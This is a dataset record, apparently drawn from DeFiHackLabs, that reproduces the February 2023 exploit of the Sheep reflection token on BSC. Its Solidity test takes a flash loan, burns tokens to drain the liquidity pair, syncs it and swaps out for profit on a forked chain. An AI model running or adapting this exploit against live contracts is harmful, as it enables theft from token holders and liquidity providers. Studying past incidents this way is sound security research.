@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230210_sheep",
+  "slug": "sheep_reflectiontoken",
+  "vuln_type": "Reflection token",
+  "protocol_name": "- Sheep",
+  "attack_date": "2023-02-10",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "- Sheep - Reflection token - Lost: ~$3K - Lost: ~$3K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BlockSecTeam/status/1623999717482045440\n// https://twitter.com/BlockSecTeam/status/1624077078852210691\n// @TX\n// https://bscscan.com/tx/0x61293c6dd5211a98f1a26c9f6821146e12fb5e20c850ad3ed2528195c8d4c98e\n// Related Events\n// https://github.com/SunWeb3Sec/DeFiHackLabs/#20230207---fdp---reflection-token\n// https://github.com/SunWeb3Sec/DeFiHackLabs/#20230126---tinu---reflection-token\n\ninterface RDeflationERC20 is IERC20 {\n    function burn(\n        uint256 amount\n    ) external;\n}\n\ncontract ContractTest is Test {\n    RDeflationERC20 SHEEP = RDeflationERC20(0x0025B42bfc22CbbA6c02d23d4Ec2aBFcf6E014d4);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x912DCfBf1105504fB4FF8ce351BEb4d929cE9c24);\n    address dodo = 0x0fe261aeE0d1C4DFdDee4102E82Dd425999065F4;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 25_543_755);\n    }\n\n    function testExploit() public {\n        DVM(dodo).flashLoan(380 * 1e18, 0, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\"Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        WBNBToSHEEP();\n        while (SHEEP.balanceOf(address(Pair)) > 2) {\n            uint256 burnAmount = SHEEP.balanceOf(address(this));\n            SHEEP.burn(burnAmount);\n        }\n        Pair.sync();\n        SHEEPToWBNB();\n        WBNB.transfer(dodo, 380 * 1e18);\n    }\n\n    function WBNBToSHEEP() internal {\n        WBNB.approve(address(Router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(SHEEP);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WBNB.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    function SHEEPToWBNB() internal {\n        SHEEP.approve(address(Router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(SHEEP);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            SHEEP.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-02/Sheep_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$3K"
+  }
+}
